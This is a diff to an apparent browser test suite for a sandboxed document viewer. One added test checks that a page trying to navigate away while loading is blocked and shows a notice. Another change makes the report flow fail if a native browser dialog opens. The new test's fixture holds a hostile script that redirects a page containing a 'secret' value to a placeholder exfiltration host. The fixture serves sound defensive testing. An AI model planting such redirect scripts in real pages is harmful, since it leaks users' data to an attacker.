@@ -418,6 +418,14 @@ test('when a document tries to leave, the frame shows a Herculaneum notice, not 
   }
 });
 
+test('a document that tries to leave while it is still loading also gets the notice in its frame', needsScripts, async () => {
+  const doc = await newDoc('journey: notice at once', `<p id="t">secret figure 1234</p><script>location = '${EXFIL}/s?now';</script>`);
+  const { page, frame, context } = await openWatched(doc);
+  await frame.getByText('Herculaneum stopped this document from opening another page.').waitFor(WAIT);
+  await page.getByText('Herculaneum stopped this document from opening another page.', { exact: true }).first().waitFor(WAIT);
+  await context.close();
+});
+
 test('a read-only link page sends no request outside either, and shows the notice', needsClicks, async () => {
   for (const name of ['script navigation', 'clicked link', 'meta refresh', 'form post']) {
     const doc = await newDoc(`journey: shared, leave by ${name}`, LEAVING[name].html);
@@ -841,10 +849,10 @@ test('the Report link on a document page and on a read-only link page sends the 
   const doc = await newDoc('journey: report a page');
   for (const shared of [false, true]) {
     const { page, context, policy } = await openWatched(doc, { shared });
-    if (shared) page.once('dialog', (d) => d.accept('phishing page')); // the read-only link page is a server template and asks with the browser's prompt
+    page.on('dialog', (d) => { assert.fail(`the browser's own ${d.type()} box opened`); });
     const sent = page.waitForResponse((r) => r.url().endsWith('/report') && r.request().method() === 'POST', WAIT);
     await page.locator('#report').click();
-    if (!shared) { await page.getByRole('dialog', { name: /What is wrong with this page/ }).getByRole('textbox').fill('phishing page'); await page.keyboard.press('Enter'); }
+    await page.getByRole('dialog', { name: /What is wrong with this page/ }).getByRole('textbox').fill('phishing page'); await page.keyboard.press('Enter');
     assert.equal((await sent).status(), 201, shared ? 'share page' : 'document page');
     await page.locator('#rmsg').getByText('the operator was told').waitFor(WAIT);
     assert.deepEqual(policy, [], 'no policy violation');
